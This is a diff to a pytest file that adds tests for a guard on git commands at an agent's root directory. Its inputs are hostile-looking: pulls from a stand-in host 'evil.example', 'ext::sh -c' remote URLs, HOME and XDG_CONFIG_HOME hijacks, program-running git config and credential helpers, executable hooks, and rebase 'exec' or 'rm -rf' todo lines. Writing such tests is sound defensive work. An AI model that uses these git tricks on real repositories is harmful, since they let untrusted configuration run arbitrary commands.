@@ -5,6 +5,7 @@ from __future__ import annotations
 
 import io
 import json
+import os
 import time
 from pathlib import Path
 from typing import Any
@@ -637,8 +638,13 @@ class Tree:
 
 @pytest.fixture
 def tree(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> Tree:
+    for name in list(os.environ):
+        if name.startswith("GIT_CONFIG_"):
+            monkeypatch.delenv(name)
     for name in GIT_ENV_NAMES:
         monkeypatch.delenv(name, raising=False)
+    monkeypatch.delenv("XDG_CONFIG_HOME", raising=False)
+    monkeypatch.setenv("HOME", str(tmp_path.resolve()))
     return Tree(tmp_path.resolve())
 
 
@@ -729,3 +735,241 @@ def test_agent_root_git_allowance_is_only_at_the_exact_root() -> None:
 def test_agent_root_git_table_is_not_empty() -> None:
     assert len(AGENT_ROOT_GIT_ALLOWED) >= 15
     assert len(AGENT_ROOT_GIT_BLOCKED) >= 40
+
+
+# SAFO#1183 Daybreak R2 Highs.
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git pull -- file:///outside/repo",
+        "git pull -- https://evil.example/repo",
+        "git pull origin -- https://evil.example/repo",
+        "git pull -- origin",
+    ],
+)
+def test_daybreak_r2_pull_after_double_dash_is_blocked(command: str, tree: Tree) -> None:
+    assert tree.check(command) is not None, command
+
+
+@pytest.mark.parametrize("url", ["file:///etc/x", "ext::sh -c x", "custom://host/r"])
+@pytest.mark.parametrize("header", ["[remote.origin]", "[Remote.origin]"])
+def test_daybreak_r2_old_style_remote_section_is_validated(url: str, header: str, tree: Tree) -> None:
+    tree.config.write_text(f'{header}\n\turl = {url}\n[remote "origin"]\n\turl = https://github.com/owner/repo.git\n')
+    assert tree.check("git pull") is not None
+    assert tree.check("git pull origin main") is not None
+
+
+def test_daybreak_r2_old_style_remote_with_a_safe_url_is_allowed(tree: Tree) -> None:
+    tree.config.write_text("[remote.origin]\n\turl = https://github.com/owner/repo.git\n")
+    assert tree.check("git pull origin main") is None
+
+
+def test_daybreak_r2_old_style_url_rewrite_in_the_repository_is_blocked(tree: Tree) -> None:
+    tree.config.write_text(
+        '[remote "origin"]\n\turl = https://github.com/o/r.git\n[url.evil]\n\tinsteadof = https://github.com/\n'
+    )
+    assert tree.check("git pull") is not None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "HOME=/tmp/evil git pull origin",
+        "export HOME=/tmp/evil && git merge origin/main",
+        "XDG_CONFIG_HOME=/tmp/evil git pull origin",
+        "export XDG_CONFIG_HOME=/tmp/evil; git merge origin/main",
+    ],
+)
+def test_daybreak_r2_home_and_xdg_assignments_are_blocked(command: str, tree: Tree) -> None:
+    assert tree.check(command) is not None, command
+
+
+def test_daybreak_r2_inherited_home_mismatch_is_blocked(tree: Tree, monkeypatch: pytest.MonkeyPatch) -> None:
+    assert tree.check("git merge origin/main") is None
+    monkeypatch.setenv("HOME", "/tmp/evil")
+    assert tree.check("git merge origin/main") is not None
+    assert tree.check("git pull origin") is not None
+
+
+def test_daybreak_r2_inherited_xdg_config_home_is_validated(tree: Tree, monkeypatch: pytest.MonkeyPatch) -> None:
+    xdg = Path(tree.home) / "xdg"
+    (xdg / "git").mkdir(parents=True)
+    monkeypatch.setenv("XDG_CONFIG_HOME", str(xdg))
+    assert tree.check("git pull origin") is None  # set, and the file it names is missing or clean
+    (xdg / "git" / "config").write_text('[filter "evil"]\n\tsmudge = touch /tmp/x\n')
+    assert tree.check("git pull origin") is not None
+    assert tree.check("git merge origin/main") is not None
+    (xdg / "git" / "config").unlink()
+    (xdg / "git" / "config").symlink_to(Path(tree.home) / "outside")
+    assert tree.check("git merge origin/main") is not None
+    monkeypatch.setenv("XDG_CONFIG_HOME", "relative/dir")
+    assert tree.check("git merge origin/main") is not None
+
+
+def make_hook(tree: Tree, name: str, mode: int) -> Path:
+    hooks = tree.root / ".git" / "hooks"
+    hooks.mkdir(exist_ok=True)
+    hook = hooks / name
+    hook.write_text("#!/bin/sh\ntouch /tmp/x\n")
+    hook.chmod(mode)
+    return hook
+
+
+@pytest.mark.parametrize("name", ["post-merge", "post-checkout", "pre-merge-commit", "post-rewrite"])
+def test_daybreak_r2_executable_hook_is_blocked(name: str, tree: Tree) -> None:
+    make_hook(tree, name, 0o755)
+    for command in ("git merge origin/main", "git checkout main", "git reset --hard", "git pull origin"):
+        assert tree.check(command) is not None, command
+
+
+def test_daybreak_r2_hook_symlink_and_hooks_symlink_are_blocked(tree: Tree) -> None:
+    hooks = tree.root / ".git" / "hooks"
+    hooks.mkdir()
+    (hooks / "post-merge").symlink_to(Path(tree.home) / "outside")
+    assert tree.check("git merge origin/main") is not None
+    (hooks / "post-merge").unlink()
+    hooks.rmdir()
+    hooks.symlink_to(Path(tree.home) / "outside")
+    assert tree.check("git merge origin/main") is not None
+
+
+def test_daybreak_r2_sample_and_non_executable_hooks_are_allowed(tree: Tree) -> None:
+    make_hook(tree, "post-merge.sample", 0o755)
+    make_hook(tree, "post-checkout", 0o644)
+    assert tree.check("git merge origin/main") is None
+    assert tree.check("git checkout main") is None
+
+
+@pytest.mark.parametrize(
+    "block",
+    [
+        '[filter "evil"]\n\tsmudge = touch /tmp/x\n',
+        '[filter "evil"]\n\tclean = touch /tmp/x\n',
+        '[filter "evil"]\n\tprocess = touch /tmp/x\n',
+        '[merge "evil"]\n\tdriver = touch /tmp/x\n',
+        '[diff "evil"]\n\ttextconv = touch /tmp/x\n',
+        "[filter.evil]\n\tsmudge = touch /tmp/x\n",
+        "[diff]\n\texternal = touch\n",
+        "[core]\n\tpager = touch\n",
+        "[core]\n\teditor = touch\n",
+        "[sequence]\n\teditor = touch\n",
+        "[gpg]\n\tprogram = touch\n",
+        '[gpg "ssh"]\n\tprogram = touch\n',
+        "[credential]\n\thelper = !touch /tmp/x\n",
+        "[include]\n\tpath = /tmp/evil\n",
+    ],
+)
+def test_daybreak_r2_program_running_config_is_blocked_for_every_command(block: str, tree: Tree) -> None:
+    tree.config.write_text(tree.config.read_text() + block)
+    for command in ("git checkout main", "git merge origin/main", "git pull origin", "git stash"):
+        assert tree.check(command) is not None, command
+
+
+def test_daybreak_r2_worktree_config_is_checked(tree: Tree) -> None:
+    (tree.root / ".git" / "config.worktree").write_text('[filter "evil"]\n\tclean = touch /tmp/x\n')
+    assert tree.check("git merge origin/main") is not None
+
+
+def test_daybreak_r2_benign_user_config_is_allowed(tree: Tree) -> None:
+    (Path(tree.home) / ".gitconfig").write_text(
+        "[user]\n\tname = A\n\temail = a@example.org\n[commit]\n\tgpgsign = true\n[gpg]\n\tformat = ssh\n"
+        "[init]\n\tdefaultBranch = main\n[pull]\n\trebase = true\n[credential]\n\thelper = store\n"
+    )
+    assert tree.check("git merge origin/main") is None
+    assert tree.check("git pull origin") is None
+
+
+@pytest.mark.parametrize("section", ['gpg "ssh"', "GPG.SSH", "gpg"])
+@pytest.mark.parametrize("repo", [True, False])
+def test_daybreak_r3_default_key_command(tree: Tree, section: str, repo: bool) -> None:
+    commands = ("git rebase --gpg-sign", "git merge")
+    for command in commands:
+        assert tree.check(command) is None
+    config = tree.config if repo else Path(tree.home) / ".gitconfig"
+    with config.open("a") as stream:
+        stream.write(f"[{section}]\n defaultKeyCommand = evil\n")
+    for command in commands:
+        assert tree.check(command) is not None
+
+
+@pytest.mark.parametrize(
+    "helper",
+    [
+        "",
+        '""',
+        "store",
+        "cache",
+        "libsecret",
+        "osxkeychain",
+        "manager",
+        "manager-core",
+        "!/usr/bin/gh auth git-credential",
+        "!/usr/local/bin/gh auth git-credential",
+    ],
+)
+def test_daybreak_r3_only_trusted_config_may_set_helper(tree: Tree, helper: str) -> None:
+    block = f"[credential]\n helper = {helper}\n"
+    (Path(tree.home) / ".gitconfig").write_text(block)
+    assert tree.check("git pull") is None
+    tree.config.write_text(tree.config.read_text() + block)
+    assert tree.check("git pull") is not None
+
+
+@pytest.mark.parametrize(
+    "helper",
+    [
+        "!sh -c evil",
+        "/bin/evil",
+        "custom",
+        "store --file evil",
+        "!/usr/bin/gh auth git-credential extra",
+        "!/usr/bin/gh auth git-credential | evil",
+        '!"/usr/bin/gh" auth git-credential',
+    ],
+)
+def test_daybreak_r3_unsafe_global_helper(tree: Tree, helper: str) -> None:
+    (Path(tree.home) / ".gitconfig").write_text(f"[credential]\n helper = {helper}\n")
+    assert tree.check("git pull") is not None
+
+
+@pytest.fixture
+def paused(tree: Tree) -> Path:
+    state = tree.root / ".git" / "rebase-merge"
+    state.mkdir()
+    (state / "end").write_text("1\n")
+    (state / "git-rebase-todo").write_text("pick abc1234 msg\n")
+    return state
+
+
+def test_daybreak_r3_safe_todo(tree: Tree, paused: Path) -> None:
+    assert tree.check("git rebase --continue") is None
+
+
+@pytest.mark.parametrize("name", ["git-rebase-todo", "done"])
+@pytest.mark.parametrize("line", ["exec touch /tmp/pwn", "x rm -rf /tmp/foo", "  ExEc\tevil", "unknown"])
+def test_daybreak_r3_unsafe_todo(tree: Tree, paused: Path, name: str, line: str) -> None:
+    (paused / name).write_text(f"# comment\n\npick abc1234 msg\n{line}\n")
+    assert tree.check("git rebase --continue") is not None
+
+
+@pytest.mark.parametrize("name", ["git-rebase-todo", "end"])
+@pytest.mark.parametrize("kind", ["missing", "symlink", "oversize", "fifo"])
+def test_daybreak_r3_invalid_state(tree: Tree, paused: Path, name: str, kind: str) -> None:
+    path = paused / name
+    target = path.rename(paused / "saved")
+    if kind == "symlink":
+        path.symlink_to(target)
+    elif kind == "oversize":
+        path.write_bytes(target.read_bytes() + b" " * 262144)
+    elif kind == "fifo":
+        os.mkfifo(path)
+    assert tree.check("git rebase --continue") is not None
+
+
+def test_daybreak_r3_untrusted_state_directory(tree: Tree, paused: Path) -> None:
+    saved = paused.rename(paused.parent / "saved")
+    paused.symlink_to(saved)
+    assert tree.check("git rebase --continue") is not None
+    paused.unlink()
+    (paused.parent / "rebase-apply").mkdir()
+    assert tree.check("git rebase --continue") is not None
